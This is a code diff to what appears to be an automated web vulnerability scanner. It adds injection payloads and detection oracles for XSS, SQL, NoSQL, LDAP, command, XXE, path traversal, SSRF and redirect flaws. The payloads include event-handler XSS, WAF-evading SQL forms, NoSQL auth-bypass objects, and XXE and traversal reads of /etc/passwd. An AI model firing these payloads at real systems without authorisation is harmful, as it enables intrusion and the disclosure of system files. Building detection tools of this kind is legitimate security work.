@@ -47,7 +47,6 @@ PAYLOAD_LEVELS = {"safe", "balanced"}
 # maps payload id -> DNS label suffix used in the embedded callback host.
 OOB_TOKEN_SUFFIX = {"ssrf_marker": "ssrfoob", "ssrf_proto": "ssrfoob",
                     "cmd_oob": "cmdoob", "xxe_oob": "xxeoob"}
-TIME_PROBE_IDS = {"sqli_time", "sqli_time_pg", "sqli_time_mssql"}
 CONTEXTS = {"html", "attr", "js", "url", "unknown"}
 # Classes whose detection requires the attack payload's own syntax (not just
 # the benign marker) to appear verbatim in the response. An echoing parameter
@@ -65,9 +64,44 @@ SQL_ERROR_RE = re.compile(
 # where an AND condition can never authenticate (the trailing comment
 # truncates the password predicate).
 BOOL_PAIRS = (("sqli_bool_true", "sqli_bool_false"),
-              ("sqli_or_true", "sqli_or_false"))
+              ("sqli_or_true", "sqli_or_false"),
+              # Numeric-context pair (no quotes/marker prefix): the only
+              # shape that can fire when the parameter is cast to a number
+              # in SQL. Sent at the safe level; on string contexts both
+              # branches compare as plain strings and stay identical.
+              ("sqli_num_true", "sqli_num_false"),
+              # Evasion pairs (balanced): double-quoted string contexts and
+              # WAFs that block the plain-space OR form.
+              ("sqli_dq_true", "sqli_dq_false"),
+              ("sqli_cmt_true", "sqli_cmt_false"))
 BOOL_TRUE_IDS = {pair[0] for pair in BOOL_PAIRS}
 BOOL_FALSE_IDS = {pair[1] for pair in BOOL_PAIRS}
+
+# Blind command probes share the SQLi time oracle (median baseline +
+# repeated probes must all clear the threshold).
+TIME_PROBE_IDS = {"sqli_time", "sqli_time_pg", "sqli_time_mssql",
+                  "cmd_time_posix", "cmd_time_win"}
+
+# Known-file disclosure oracles: probe_id -> (content marker, reason).
+# Fires only when the marker appears in the probe response but not the
+# baseline, proving the server actually read the target file.
+FILE_ORACLES = {
+    "traversal_passwd": ("root:", "passwd_disclosure"),
+    "traversal_winini": ("[extensions]", "winini_disclosure"),
+    "xxe_file": ("root:", "xxe_file_disclosure"),
+}
+
+# SSTI oracles: probe_id -> (expected result, source expressions). The
+# result must appear while the source expression must not, proving the
+# template engine evaluated the expression instead of echoing it.
+SSTI_ORACLES = {
+    "ssti_jinja": ("49", ("7*7", "7 * 7")),
+    "ssti_ruby": ("49", ("7*7", "7 * 7")),
+    "ssti_erb": ("49", ("7*7", "7 * 7")),
+    "ssti_jinja_sq": ("64", ("8*8", "8 * 8")),
+    "ssti_jinja_str": ("7777777", ("7*'7'", '7* "7"')),
+    "ssti_dollar": ("49", ("${7*7}", "7*7")),
+}
 
 _SENSITIVE_KEY_RE = re.compile(r"(?i)(pass|secret|token|api[_-]?key|credential)")
 
@@ -379,6 +413,12 @@ class VulnResearchEngine:
     def _payloads(self, vuln_class: str, context: str, level: str,
                   marker: str) -> list[dict]:
         if vuln_class == "xss":
+            # Reflection-context detection from a static baseline is unreliable
+            # (a page can contain <script> while the reflection sink is an
+            # attribute, and vice versa), so send the breakout payload for
+            # every context at the safe level. Each payload only triggers
+            # when its own syntax reflects verbatim; a sink that escapes the
+            # breakout characters reflects none of them.
             table = {
                 "html": f"<b>{marker}</b>",
                 "attr": f'\"><u>{marker}</u>',
@@ -386,10 +426,32 @@ class VulnResearchEngine:
                 "url": f"javascript:{marker}",
                 "unknown": f"<i>{marker}</i>",
             }
-            out = [{"id": "xss_ctx", "value": table.get(context,
-                                                         table["unknown"])}]
+            detected = table.get(context, table["unknown"])
+            out = [{"id": "xss_ctx", "value": detected}]
+            for name_ctx in ("html", "attr", "js", "url"):
+                if table[name_ctx] != detected:
+                    out.append({"id": f"xss_{name_ctx}",
+                                "value": table[name_ctx]})
             if level == "balanced":
                 out.append({"id": "xss_svg", "value": f"<svg>{marker}</svg>"})
+                # Event-handler / filter-evasion breakouts. Each still
+                # embeds the marker and only triggers on verbatim syntax
+                # reflection, so escaped sinks stay quiet.
+                out += [
+                    {"id": "xss_svg_onload",
+                     "value": f"<svg onload=alert(1)>{marker}</svg>"},
+                    {"id": "xss_img_onerror",
+                     "value": f"<img src=x onerror=alert(1)>{marker}"},
+                    {"id": "xss_attr_svg",
+                     "value": f'\"><svg onload=alert(1)>{marker}</svg>'},
+                    {"id": "xss_script_breakout",
+                     "value": f"</script><svg onload=alert(1)>{marker}"},
+                    {"id": "xss_mixedcase",
+                     "value": f"<ScRiPt>{marker}</ScRiPt>"},
+                    {"id": "xss_details",
+                     "value": f"<details open ontoggle=alert(1)>{marker}"
+                              f"</details>"},
+                ]
             return out
         if vuln_class == "sqli":
             out = [
@@ -403,8 +465,28 @@ class VulnResearchEngine:
                  "value": f"{marker}' OR '1'='1' -- "},
                 {"id": "sqli_or_false",
                  "value": f"{marker}' OR '1'='2' -- "},
+                # Numeric pair: no quote/marker prefix, for parameters the
+                # backend casts into SQL as numbers.
+                {"id": "sqli_num_true", "value": "1 OR 1=1"},
+                {"id": "sqli_num_false", "value": "1 OR 1=2"},
             ]
             if level == "balanced":
+                # Double-quoted string contexts and comment-evasion forms
+                # for WAFs that pattern-match the plain-space OR shape.
+                out += [
+                    {"id": "sqli_dq_true",
+                     "value": f'{marker}" OR "1"="1" -- '},
+                    {"id": "sqli_dq_false",
+                     "value": f'{marker}" OR "1"="2" -- '},
+                    {"id": "sqli_cmt_true",
+                     "value": f"{marker}'/**/OR/**/1=1-- -"},
+                    {"id": "sqli_cmt_false",
+                     "value": f"{marker}'/**/OR/**/1=2-- -"},
+                    # UNION column-count error oracle (SELECT NULL only,
+                    # never extracts data).
+                    {"id": "sqli_union_error",
+                     "value": f"{marker}' UNION SELECT NULL-- -"},
+                ]
                 out.append({"id": "sqli_time_zero",
                             "value": f"{marker}' AND SLEEP(0) AND '1'='1"})
                 delay = self._delay_literal()
@@ -426,14 +508,26 @@ class VulnResearchEngine:
             ]
             if level == "balanced":
                 out.append({"id": "ssti_dollar", "value": "${7*7}"})
+                # Distinct-result oracles fingerprint the engine family and
+                # defeat pages that merely contain the literal 49.
+                out.append({"id": "ssti_jinja_sq", "value": "{{8*8}}"})
+                out.append({"id": "ssti_jinja_str", "value": "{{7*'7'}}"})
             return out
         if vuln_class == "nosql":
             out = [
                 {"id": "nosql_ne", "value": f"{marker}' || '1'=='1"},
                 {"id": "nosql_op", "value": f"{marker}\"; $ne: null; \""},
+                # JSON operator objects: the actual Mongo auth-bypass shape.
+                # _build_request parses these back into JSON objects.
+                {"id": "nosql_ne_obj", "value": '{"$ne": null}'},
+                {"id": "nosql_gt_obj", "value": '{"$gt": ""}'},
             ]
             if level == "balanced":
                 out.append({"id": "nosql_gt", "value": f"{marker}\"; $gt: \"\"; \""})
+                out.append({"id": "nosql_regex_obj",
+                            "value": '{"$regex": ".*"}'})
+                out.append({"id": "nosql_exists_obj",
+                            "value": '{"$exists": true}'})
             return out
         if vuln_class == "ldap":
             out = [
@@ -442,11 +536,21 @@ class VulnResearchEngine:
             ]
             if level == "balanced":
                 out.append({"id": "ldap_admin", "value": f"{marker}admin)(&)"})
+                out.append({"id": "ldap_exists",
+                            "value": f"{marker}*)(objectClass=*)"})
             return out
         if vuln_class == "command":
             out = [{"id": "cmd_semicolon", "value": f";{marker};"}]
             if level == "balanced":
                 out.append({"id": "cmd_subshell", "value": f"$({marker})"})
+                # Blind timing probes (POSIX + Windows): adjudicated by the
+                # repeated elapsed-time oracle, no output reflection needed.
+                delay = self._delay_literal()
+                out.append({"id": "cmd_time_posix",
+                            "value": f";sleep {delay};"})
+                out.append({"id": "cmd_time_win",
+                            "value": f"& ping -n {int(float(delay)) + 1} "
+                                     f"127.0.0.1 >nul &"})
                 oob_host = self._oob_host()
                 if oob_host:
                     out.append({"id": "cmd_oob",
@@ -457,6 +561,12 @@ class VulnResearchEngine:
             out = [{"id": "xxe_entity",
                     "value": f'<!DOCTYPE x [<!ENTITY xxe "{marker}">]>'
                              f"<x>&xxe;</x>"}]
+            if level == "balanced":
+                # Local-file disclosure proof (read-only): root: line in
+                # the response is the oracle, no external fetch involved.
+                out.append({"id": "xxe_file",
+                            "value": '<!DOCTYPE x [<!ENTITY xxe SYSTEM '
+                                     '"file:///etc/passwd">]><x>&xxe;</x>'})
             oob_host = self._oob_host()
             if oob_host:
                 out.append({"id": "xxe_oob",
@@ -475,6 +585,8 @@ class VulnResearchEngine:
             if level == "balanced":
                 out.append({"id": "ssrf_proto",
                             "value": f"//{host}/"})
+                out.append({"id": "ssrf_https",
+                            "value": f"https://{host}/"})
             return out
         if vuln_class == "upload":
             out = [{"id": "upload_marker", "value": marker,
@@ -483,10 +595,21 @@ class VulnResearchEngine:
             return out
         if vuln_class == "traversal":
             out = [{"id": "traversal_marker",
-                    "value": f"..%2f..%2f..%2f{marker}"}]
+                    "value": f"..%2f..%2f..%2f{marker}"},
+                   # Known-file read: a successful traversal returns the
+                   # passwd table, whose root: line is the oracle (the
+                   # marker payload above only fires on verbatim echo).
+                   {"id": "traversal_passwd",
+                    "value": "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd"}]
             if level == "balanced":
                 out.append({"id": "traversal_filter",
                             "value": f"....//....//{marker}"})
+                # Double-encoding evasion for one layer of URL decoding,
+                # plus the Windows known-file oracle.
+                out.append({"id": "traversal_doubleenc",
+                            "value": f"..%252f..%252f..%252f{marker}"})
+                out.append({"id": "traversal_winini",
+                            "value": "..%2f..%2f..%2f..%2fwindows%2fwin.ini"})
             return out
         if vuln_class == "redirect":
             collaborator = str(self._conf("collaborator_domain", "") or "")
@@ -494,6 +617,8 @@ class VulnResearchEngine:
             out = [{"id": "redirect_marker", "value": f"https://{host}/"}]
             if level == "balanced":
                 out.append({"id": "redirect_proto", "value": f"//{host}/"})
+                out.append({"id": "redirect_backslash",
+                            "value": f"/\\{host}/"})
             return out
         raise ValueError(f"unsupported vuln class: {vuln_class}")
 
@@ -560,6 +685,28 @@ class VulnResearchEngine:
                                   endpoint=base_url, method=method)
             mat = self.materializer.materialize(candidate, value, base_url="")
             out_body = mat.get("body", "")
+            if loc == "json" and param:
+                # A payload that is itself a JSON object/array (NoSQL
+                # operator injection) must be sent as a structured value,
+                # not as an escaped JSON string.
+                try:
+                    structured = json.loads(value)
+                except Exception:
+                    structured = None
+                if isinstance(structured, (dict, list)):
+                    if body:
+                        try:
+                            parsed = json.loads(body)
+                        except Exception:
+                            parsed = None
+                        if isinstance(parsed, dict):
+                            parsed[param] = structured
+                            out_body = json.dumps(parsed)
+                    else:
+                        out_body = json.dumps({param: structured})
+                    mat.setdefault("headers", {})["Content-Type"] = \
+                        "application/json"
+                    return mat["url"], out_body, mat.get("headers", {})
             if body and loc in ("json", "xml", "form", "body", "urlencoded") \
                     and method not in ("GET", "HEAD") and param:
                 # Preserve sibling fields from the discovered request
@@ -631,6 +778,11 @@ class VulnResearchEngine:
                   and diff["probe_status"] >= 500
                   and diff["baseline_status"] < 500):
                 triggered, reason = True, "sql_error_status"
+            elif probe_id == "sqli_union_error" and (
+                    SQL_ERROR_RE.search(body)
+                    or (diff["probe_status"] >= 500
+                        and diff["baseline_status"] < 500)):
+                triggered, reason = True, "sql_union_error"
             elif probe_id in BOOL_TRUE_IDS or probe_id in BOOL_FALSE_IDS:
                 triggered = bool(diff["body_changed"] or
                                  diff["length_changed"] or
@@ -644,14 +796,55 @@ class VulnResearchEngine:
                 if (probe_ms - base_ms >= self._time_threshold() * 1000.0
                         and reproducible):
                     triggered, reason = True, "time_based_blind"
+        elif probe_id in FILE_ORACLES:
+            oracle, file_reason = FILE_ORACLES[probe_id]
+            if oracle in body and oracle not in _body(baseline):
+                triggered, reason = True, file_reason
+        elif vuln_class == "command" and probe_id in TIME_PROBE_IDS:
+            base_ms = float((baseline or {}).get("elapsed_ms") or 0.0)
+            probe_ms = float((probe or {}).get("elapsed_ms") or 0.0)
+            reproducible = bool((probe or {}).get("reproducible", True))
+            if (probe_ms - base_ms >= self._time_threshold() * 1000.0
+                    and reproducible):
+                triggered, reason = True, "time_based_blind"
+        elif probe_id == "xss_url":
+            # The javascript: payload carries no escapable syntax, so a
+            # verbatim reflection anywhere (even HTML-escaped text) would
+            # match. It only fires when the payload lands as an href value.
+            if payload_value and re.search(
+                    r"(?i)href\s*=\s*['\"]?\s*"
+                    + re.escape(str(payload_value)), body):
+                triggered, reason = True, "href_javascript_reflected"
         elif vuln_class in SYNTAX_CLASSES:
             if syntax_seen and (diff["body_changed"] or
                                 diff["length_changed"] or
                                 diff["status_changed"]):
                 triggered, reason = True, "payload_syntax_reflected"
         elif vuln_class == "ssti":
-            if "49" in body and "49" not in _body(baseline):
-                triggered, reason = True, "template_eval_marker"
+            # Fires only when the expected result appears AND the source
+            # expression does not: a page merely containing "49" (prices,
+            # ids) or echoing the literal payload is not template eval.
+            oracle = SSTI_ORACLES.get(probe_id)
+            if oracle is None and probe_id not in SSTI_ORACLES:
+                oracle = ("49", ("7*7", "7 * 7"))
+            if oracle is not None:
+                expected, exprs = oracle
+                if (expected in body and expected not in _body(baseline)
+                        and not any(e in body for e in exprs)):
+                    triggered, reason = True, "template_eval_marker"
+        elif vuln_class == "nosql":
+            if probe_id.startswith("nosql_") and (
+                    diff["location_changed"]
+                    or (diff["status_changed"]
+                        and diff["probe_status"] < 400
+                        and diff["baseline_status"] >= 400)):
+                # Auth-style differential: operator payload turned a failed
+                # login (4xx) into a success (2xx/redirect). A bare 5xx on
+                # the probe is an error page, not a bypass.
+                triggered, reason = True, "auth_bypass_differential"
+            elif marker_seen and (diff["body_changed"] or
+                                  diff["length_changed"]):
+                triggered, reason = True, "marker_reflected_differential"
         elif vuln_class == "redirect":
             location = _header(probe, "location")
             if marker_seen and location:
@@ -905,7 +1098,75 @@ class VulnResearchEngine:
             "candidates": [r for r in results if r.get("candidate_id")],
         }
 
-    def audit_discovered(self, classes=INJECTION_CLASSES, limit: int = 100,
+    def _classes_for_candidate(self, candidate) -> list[str]:
+        """Pick injection classes from parameter semantics, not uniformly.
+
+        Auditing every class at every parameter is why pipelines burn their
+        budget (and emit needs_manual noise) on irrelevant probes: a numeric
+        id cannot be a string-XSS sink, a file parameter is a traversal
+        target not an LDAP filter, and only auth-shaped inputs warrant
+        NoSQL/LDAP operator probes. Explicit ``classes=`` on
+        ``audit_discovered`` still overrides this selection.
+        """
+        name = str(getattr(candidate, "name", "") or "").lower()
+        cat = str(getattr(candidate, "category", "") or "").lower()
+        ep = str(getattr(candidate, "endpoint", "") or "").lower()
+        loc = str(getattr(candidate, "location", "") or "query").lower()
+        sample = str(getattr(candidate, "value_sample", "") or "").strip()
+        numeric = bool(
+            re.fullmatch(r"\d+", sample)
+            or re.fullmatch(r"[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}"
+                            r"-[0-9a-f]{12}", sample, re.IGNORECASE)
+            or re.fullmatch(r"[\w-]*?(^id$|_id$|uuid|guid|_ref$|_sku$|_zip$|"
+                            r"_count$|_limit$|_offset$|_page$|_num$|"
+                            r"(user|object|account|customer|order|product|"
+                            r"session)_?id$)", name)
+            or cat == "object_id")
+        authish = bool(
+            cat in ("auth", "authz", "user_id", "sensitive")
+            or re.search(r"(login|auth|signin|sign-in|passwd|password|"
+                         r"username|user|email|mail|uid|token|session)",
+                         f"{ep} {name}"))
+        fileish = bool(
+            cat in ("file_path", "upload")
+            or re.search(r"(file|path|template|include|download|upload|doc|"
+                         r"page|image|media|attachment|filename)", name))
+        urlish = bool(
+            cat == "redirect"
+            or re.search(r"(^|_)(url|uri|next|return|redirect|callback|"
+                         r"webhook|host|fetch|proxy|src|link|target)($|_)",
+                         name))
+        wanted: set[str] = {"sqli"}
+        if not numeric:
+            wanted.add("xss")
+        if fileish:
+            wanted.add("traversal")
+        if urlish:
+            wanted.update(["ssrf", "traversal"])
+        if loc == "xml" or sample.startswith("<"):
+            wanted.add("xxe")
+        if authish or loc == "json":
+            wanted.add("nosql")
+        if cat in ("auth", "authz") or "ldap" in ep or "directory" in ep:
+            if re.search(r"(user|uid|login|cn|ou|dn|filter|search|name)", name):
+                wanted.add("ldap")
+        if not numeric and (
+                name in ("q", "s", "keyword", "term", "input", "value")
+                or re.search(r"(query|search|title|content|message|template|"
+                             r"preview|comment|subject|body|text|name)",
+                             name)
+                or "{{" in sample or "${" in sample):
+            wanted.add("ssti")
+        if re.search(r"(cmd|command|exec|shell|ping)", name) or (
+                name in ("ip", "host", "hostname")
+                and re.search(r"(diag|ping|test|trace|mtr)", ep)):
+            wanted.add("command")
+        order = ("sqli", "xss", "nosql", "traversal", "ssrf", "xxe", "ssti",
+                 "ldap", "command")
+        picked = [c for c in order if c in wanted]
+        return picked or ["sqli", "xss"]
+
+    def audit_discovered(self, classes=None, limit: int = 100,
                          **kwargs) -> dict:
         """Auto-discover injection points from existing intel and audit each.
 
@@ -980,8 +1241,10 @@ class VulnResearchEngine:
             selected.append((endpoint, candidate))
         for endpoint, candidate in selected:
             try:
+                chosen = classes if classes is not None else \
+                    self._classes_for_candidate(candidate)
                 results.append(self.audit(
-                    endpoint, param=candidate.name, classes=classes,
+                    endpoint, param=candidate.name, classes=chosen,
                     method=candidate.method,
                     body=candidate.body_template or None,
                     input_location=candidate.location, **kwargs))
